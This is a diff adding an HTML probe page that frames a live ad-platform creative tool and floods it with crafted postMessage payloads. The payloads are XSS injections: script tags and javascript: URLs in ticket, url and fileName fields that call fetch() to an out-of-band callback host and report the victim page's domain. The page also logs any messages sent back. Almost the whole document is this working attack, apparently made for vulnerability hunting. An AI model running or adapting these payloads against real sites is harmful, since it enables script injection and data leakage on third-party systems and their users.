@@ -1,0 +1,25 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>series_gen bridge probe</title></head>
+<body>
+<h3>series_gen bridge probe</h3>
+<pre id="log" style="font-size:11px">starting</pre>
+<iframe id="f" src="https://ads.tiktok.com/creative_tools_sub/series_gen" width="1100" height="500"></iframe>
+<script>
+const LOG=document.getElementById('log');
+function log(s){LOG.textContent+='\n'+new Date().toISOString().slice(11,19)+' '+s;}
+window.addEventListener('message',e=>{try{log('MSG '+e.origin+' '+JSON.stringify(e.data).slice(0,400));}catch(x){log('MSG unparseable');}});
+const f=document.getElementById('f');
+const ID="parent";
+const payloads=[{"type": "init", "data": {"userId": "u1", "accountId": "123", "source": "series_center", "language": "en", "mockTicket": "tick-<script>fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/series-init-ticket?d='+document.domain)</script>", "mockBusinessSource": "series", "url": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/series-init-url"}}, {"type": "switch-language", "data": {"language": "en-US", "url": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/series-lang-url"}}, {"type": "switch-account", "data": {"userId": "u2", "accountId": "456", "source": "series_center", "mockTicket": "<script>fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/series-acct-ticket?d='+document.domain)</script>"}}, {"type": "asset-stored", "data": {"url": "javascript:fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/series-asset-url?d='+encodeURIComponent(document.domain))", "vid": "v1", "fileHash": "h", "fileName": "javascript:fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/series-asset-fileName?d='+encodeURIComponent(document.domain))"}}, {"type": "asset-stored", "data": {"url": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/series-asset-mark", "vid": "v2"}}, {"type": "asset-stored", "data": {"url": ["javascript:fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/arr/series-asset-arr?d='+encodeURIComponent(document.domain))", "x"], "vid": "v3"}}, {"type": "navigate", "data": {"url": "javascript:fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/series-navigate-url?d='+encodeURIComponent(document.domain))"}}];
+function fire(tag){
+  if(!f.contentWindow){log('no contentWindow');return;}
+  for(const p of payloads){f.contentWindow.postMessage({code:0,id:ID,type:p.type,data:p.data},'*');log('post '+(tag||'')+' '+p.type);}
+  log('iframe src now: '+f.getAttribute('src'));
+}
+f.addEventListener('load',()=>{log('iframe load src='+f.getAttribute('src'));setTimeout(()=>fire('load+0.8'),800);setTimeout(()=>fire('load+2.5'),2500);});
+setTimeout(()=>{log('timer4');fire('timer4');},4000);
+setTimeout(()=>{log('timer8');fire('timer8');},8000);
+setInterval(()=>{const s=f.getAttribute('src');if(s!==window.__last){window.__last=s;log('SRC ATTR CHANGED -> '+s);}},1000);
+</script>
+</body></html>
